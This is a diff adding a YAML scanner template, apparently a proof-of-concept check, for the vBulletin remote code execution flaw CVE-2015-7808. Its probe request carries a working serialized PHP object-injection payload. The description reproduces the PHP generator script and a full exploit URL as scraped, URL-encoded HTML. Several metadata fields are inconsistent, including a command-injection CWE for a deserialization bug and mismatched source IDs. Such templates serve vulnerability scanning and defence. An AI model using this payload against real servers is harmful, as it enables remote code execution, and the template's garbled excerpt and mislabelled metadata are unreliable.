@@ -1,0 +1,116 @@
+Id:
+VulnIde: 'vuln-Tss-4570'
+Name: '（CVE-2015-7808）VBulletin 远程命令执行漏洞'
+CVEId: 'CVE-2015-7808'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/ajax/api/hook/decodeArguments?arguments=O%3A12%3A%22vB_dB_Result%22%3A2%3A%7Bs%3A5%3A%22%00%2A%00db%22%3BO%3A17%3A%22vB_Database_MySQL%22%3A1%3A%7Bs%3A9%3A%22functions%22%3Ba%3A1%3A%7Bs%3A11%3A%22free_result%22%3Bs%3A6%3A%22assert%22%3B%7D%7Ds%3A12%3A%22%00%2A%00recordset%22%3Bs%3A9%3A%22phpinfo%28%29%22%3B%7D'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2015-7808）VBulletin 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="b1105b8e"%3E（CVE-2015-7808）远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EVBulletin VBulletin 5.1.4 - 5.1.9%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E$ php << 'eof'
+   <?php
+   class vB_Database_MySQL{
+   public $functions = array();
+   public function __construct() 
+   {
+   $this->functions['free_result'] = 'assert';
+   }
+   }
+   class vB_dB_Result {
+   protected $db;
+   protected $recordset;
+   public function __construct()
+   {
+   $this->db = new vB_Database_MySQL();
+   $this->recordset = "phpinfo()";
+   }
+   }
+   print urlencode(serialize(new vB_dB_Result())) . "n";
+   eof
+  http://0-sec.org/ajax/api/hook/decodeArguments?arguments=O%3A12%3A%22vB_dB_Result%22%3A2%3A%7Bs%3A5%3A%22%00%2A%00db%22%3BO%3A17%3A%22vB_Database_MySQL%22%3A1%3A%7Bs%3A9%3A%22functions%22%3Ba%3A1%3A%7Bs%3A11%3A%22free_result%22%3Bs%3A6%3A%22assert%22%3B%7D%7Ds%3A12%3A%22%00%2A%00recordset%22%3Bs%3A9%3A%22phpinfo%28%29%22%3B%7D%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Eimage%3C/p%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-4710）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104710
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2015-7808）VBulletin 远程命令执行漏洞
+    Description: |
+      【语料描述】（CVE-2015-7808）VBulletin 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="b1105b8e"%3E（CVE-2015-7808）远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EVBulletin VBulletin 5.1.4 - 5.1.9%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E$ php << 'eof'
+       <?php
+       class vB_Database_MySQL{
+       public $functions = array();
+       public function __construct() 
+       {
+       $this->functions['free_result'] = 'assert';
+       }
+       }
+       class vB_dB_Result {
+       protected $db;
+       protected $recordset;
+       public function __construct()
+       {
+       $this->db = new vB_Database_MySQL();
+       $this->recordset = "phpinfo()";
+       }
+       }
+       print urlencode(serialize(new vB_dB_Result())) . "n";
+       eof
+      http://0-sec.org/ajax/api/hook/decodeArguments?arguments=O%3A12%3A%22vB_dB_Result%22%3A2%3A%7Bs%3A5%3A%22%00%2A%00db%22%3BO%3A17%3A%22vB_Database_MySQL%22%3A1%3A%7Bs%3A9%3A%22functions%22%3Ba%3A1%3A%7Bs%3A11%3A%22free_result%22%3Bs%3A6%3A%22assert%22%3B%7D%7Ds%3A12%3A%22%00%2A%00recordset%22%3Bs%3A9%3A%22phpinfo%28%29%22%3B%7D%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Eimage%3C/p%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-4710）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-4710)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-4710). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
